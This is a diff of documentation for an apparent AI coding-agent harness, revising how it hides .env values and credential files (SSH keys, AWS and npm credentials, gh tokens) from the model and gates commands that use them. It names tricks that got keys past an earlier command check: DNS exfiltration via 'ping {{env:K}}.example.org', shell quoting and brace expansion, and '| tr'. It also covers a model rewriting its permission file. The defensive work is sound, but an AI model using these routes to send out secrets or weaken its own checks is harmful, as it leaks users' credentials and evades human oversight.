@@ -200,25 +200,31 @@ is not a way to find out either.
 **What counts as a secret**, exactly - because the rule is blunt on purpose
 and it shows:
 
-1. the file is `.env`, `.env.<anything>` or `.envrc` (or a name in
-   `SECRET_FILES`), anywhere under the working directory or the git tree -
-   `apps/api/.env` in a monorepo included - except inside dependency, build
-   and cache folders (`node_modules`, `.venv`, `dist`, `build`, `target`, …).
+1. the file is `.env`, `.env<anything>` (`.env.local`, `.env-prod`) or
+   `<name>.env` (`db.env`), in any case (or a name in `SECRET_FILES`),
+   anywhere under the working directory or the git tree - `apps/api/.env` in
+   a monorepo included - except inside dependency and cache folders
+   (`node_modules`, `.venv`, `.cache`, …); the same name in several files is
+   several values, each hidden.
    A `.env` outside the project that a tool names (`read_file ../other/.env`)
    counts too. Anything with `example`, `sample`, `template`, `dist` or
    `default` in the name is skipped: those exist to be read;
-2. the line parses as `KEY=value`, `export KEY=value` or `KEY: value`, quotes
-   stripped. A quoted value that runs over several lines - a PEM key - is read
-   to its closing quote;
+2. the line parses as `KEY=value`, `export KEY=value` or `KEY: value`
+   (a BOM and UTF-16 are read too), quotes stripped, `\"` unescaped and a
+   `# comment` after the value left off. A quoted value that runs over several
+   lines - a PEM key - is read to its closing quote;
 3. the **value** is at least `SECRET_MIN_LENGTH` (8) characters, is not a
-   number, and is not one of a short list of words that are never secrets
-   (`true`, `localhost`, `production`, …).
+   short number (a port, a timeout - a 12-digit account number is hidden),
+   not a `${VARIABLE}` reference, not one of a short list of words that are
+   never secrets (`true`, `localhost`, `production`, …), and - unless the
+   name says it is a credential - not a localhost URL, an IP or a file path.
 
 Then that value is replaced **wherever it appears**, in any text going to the
 model or out over `/remote` - and so are the forms it is printed in: URL-encoded
-(a connection string, a curl line), JSON-escaped, base64'd (`| base64`), each
-line of a multi-line value on its own, and the password inside a URL-shaped
-value (`postgres://app:<password>@db`), decoded. Which is the whole point and also the surprise:
+(a connection string, a curl line), JSON-escaped, base64'd wherever it starts
+in the encoded text (`| base64`, an HTTP Basic header), each line of a
+multi-line value on its own, and the password inside a URL-shaped value
+(`postgres://app:<password>@db`), decoded. Which is the whole point and also the surprise:
 `PROJECT_DIR=aetheris` in your `.env` makes `aetheris` a secret, so
 `!dir` comes back with `{{env:PROJECT_DIR}}` where the folder name was. Nothing
 is wrong - a value that is also an ordinary word matches like an ordinary word,
@@ -243,25 +249,29 @@ neither the model nor the person would see it happen. Writing
 to keep working.
 
 **Other credential files.** `credentials.json`, `.npmrc`, `.pypirc`,
-`.netrc`, `.git-credentials`, `*.pem` and SSH private keys (`id_rsa`,
-`id_ed25519`, …) in the project, and `~/.aws/credentials`, `~/.npmrc`,
-`~/.pypirc`, `~/.netrc`, `~/.git-credentials` and `~/.ssh/id_*` in your home
-folder, have their secret values hidden as `[hidden: <file> <key>]` - only the
-keys that hold one (`client_secret`, `_authToken`, `password`,
-`aws_secret_access_key`, a private key's body), not a username or a key id.
-These are never filled back in: npm, twine, ssh and aws read their own files.
+`.netrc`, `.git-credentials`, gh's `hosts.yml`, `*.pem`, `*.key` and SSH
+private keys (`id_*`) in the project, and `~/.aws/credentials`, `~/.npmrc`,
+`~/.pypirc`, `~/.netrc`, `~/.git-credentials`, `~/.docker/config.json`,
+`~/.config/gh/hosts.yml` and every private key in `~/.ssh` in your home
+folder, have their secret values hidden as `[hidden: <file> <key>]` - every
+entry (each `.netrc` machine, each AWS profile), the keys that hold one
+(`client_secret`, `_authToken`, `password`, `aws_secret_access_key`, a token
+given as the `.git-credentials` user, a private key's body - inside a JSON
+string too), not a username or a key id. These are never filled back in:
+npm, twine, ssh and aws read their own files.
 
 #### A command that uses a secret
 
 Hiding what a command prints cannot catch every form a secret can be printed
-in - reversed, split up, hashed, or sent to a server. So whether a command
-that has a secret filled in runs at all is decided on its own, **auto mode
-or not**:
+in - reversed, split up, hashed, or sent to a server. So whether a call that
+has a secret filled in runs at all is decided on its own, **auto mode or
+not**.
 
-What you decide about a key is **where it may be sent**, not which exact
-command may send it - a model writes the same request a dozen ways. So the
-first thing that lets such a call run is a grant of a secret to a host, kept
-in the project's `.permissions.json`:
+**`call_api`: granted by where it goes.** What you decide about a key is
+where it may be sent, and a `call_api` URL says exactly that - its host is
+read by the same code that sends the request, and a URL the parsers could
+disagree about (a `\`, a control character) is not granted. Grants are kept in
+the project's permission file:
 
 ```json
 {
@@ -273,35 +283,41 @@ in the project's `.permissions.json`:
 }
 ```
 
-A call is covered when every host it reaches is granted for every secret it
-fills in. The hosts are read off the call only where that is certain: a
-`call_api` URL, or a `run_cmd` whose URLs are all there is to it - no `;`,
-`&&`, `` ` ``, `$(…)` or redirect, no proxy or `--resolve` option, no
-`NAME=value` in front, and a `|` only into an output filter (`jq`, `grep`,
-`head`, `wc`, …). Anything else - `run_python`, which builds its own
-addresses, among them - cannot be granted this way and goes to the settings
-below. A project file you have not trusted has its grants ignored: a cloned
-repository does not get to send your keys anywhere.
+A call is covered when its host is granted for every secret it fills in.
+The question for one that is not says where it goes and offers `y` (this
+once), `s` (these secrets to this host for the rest of the session), `a` (the
+same, kept) and `n`. `/secrets allow STRIPE_KEY api.stripe.com` grants one by
+hand, `/secrets rules` lists them, `/secrets remove STRIPE_KEY [host]` takes
+one back, and `/perms` shows them too. A grant is written to the permission
+file already in use (`.permissions.json`, or `permissions.json` if that is
+the one there) so its other rules stay in force.
 
-When a call is not covered, the question says where it goes and offers `y`
-(this once), `s` (these secrets to these hosts for the rest of this session),
-`a` (the same, kept in `.permissions.json`) and `n`. `/secrets allow STRIPE_KEY
-api.stripe.com` grants one by hand, `/secrets rules` lists them, `/secrets
-remove STRIPE_KEY [host]` takes one back, and `/perms` shows them too.
+**Commands (`run_cmd`, `run_python`) are never granted by host.** Where a
+shell command sends something is decided by the shell, not by the URLs in
+its text: a second host with no scheme, `ping {{env:K}}.example.org`, an
+option the shell spells out of `$'..'` or `{a,b}`, a `| tr` that turns the key
+back into text - each got a key past a reading of the command. They run under
+a `SECRET_RULES` rule naming **exactly** that command (a wildcard in a command
+rule covers nothing: it is room for `-x proxy` or a second host), after a `y`
+at the question (`a` keeps such an exact rule), or as `SECRET_USE` says.
 
 | Setting | Default | What it does |
 | :--- | :--- | :--- |
-| `SECRET_RULES` | `[]` | Rules, in the permission-rule syntax, for the calls that may use a secret: `run_cmd(curl https://api.stripe.com/*)`, `call_api(https://api.stripe.com/*)`. As with allow rules, a `;`, `&&`, `\|` or `$(…)` the rule does not itself contain is not covered |
-| `SECRET_USE` | `ask` | What happens to one no rule covers: `ask` - you are asked, even in auto mode, and no answer within `SECRET_ASK_TIMEOUT` is a no; `blind` - it runs, and the model is told only its exit code (or HTTP status), never its output; `deny` - it is not run |
-| `SECRET_ASK_TIMEOUT` | `120` | Seconds the question waits |
+| `SECRET_RULES` | `[]` | Rules, in the permission-rule syntax: an exact command (`run_cmd(...)`, wildcards escaped as `[*]`), or a `call_api(https://api.stripe.com/*)` URL pattern |
+| `SECRET_USE` | `ask` | What happens to a call nothing covers: `ask` - you are asked, even in auto mode, and no answer within `SECRET_ASK_TIMEOUT` is a no; `blind` - it runs, and the model is told only its exit code (or HTTP status), never its output: it runs in the foreground to the end, its output is not saved to a file, and a command left waiting for input is stopped; `deny` - it is not run |
+| `SECRET_ASK_TIMEOUT` | `120` | Seconds the question waits, at a terminal (for the whole question - a wrong answer does not start it again). Piped input is read as it comes |
 
-Where the hosts cannot be told, `a` at the question adds a rule for exactly
-that call to `SECRET_RULES` instead. A call that is not run is refused to the model ("it is listed for the user"),
-and the turn goes on without it. A background sub-agent or a `-p` run, with
-nobody to ask, refuses at once. `/secrets` lists them, as the model wrote them
-(placeholders, never values); `/secrets run <n>` runs one with the secret
-filled in and tells the model how it went; `/secrets forget [n]` drops one or
-all. `/secrets` also lists which files are being hidden.
+A call that is not run is refused to the model ("it is listed for the
+user"), and the turn goes on without it. A background sub-agent or a `-p`
+run, with nobody to ask, refuses at once. `/secrets` lists them, as the
+model wrote them (placeholders, never values); `/secrets run <n>` runs one
+with the secret filled in and tells the model how it went; `/secrets forget
+[n]` drops one or all. `/secrets` also lists which files are being hidden.
+
+**A permission file the model rewrites stops being trusted.** A file you
+trusted - or that the harness wrote for you, with `a` or `/secrets allow` - is
+trusted for the contents it had then. Changed by a write tool afterwards, it
+is asked about again, and until then only its `deny` rules apply.
 
 #### Never into a commit, and into an ignored .env only when you say
 
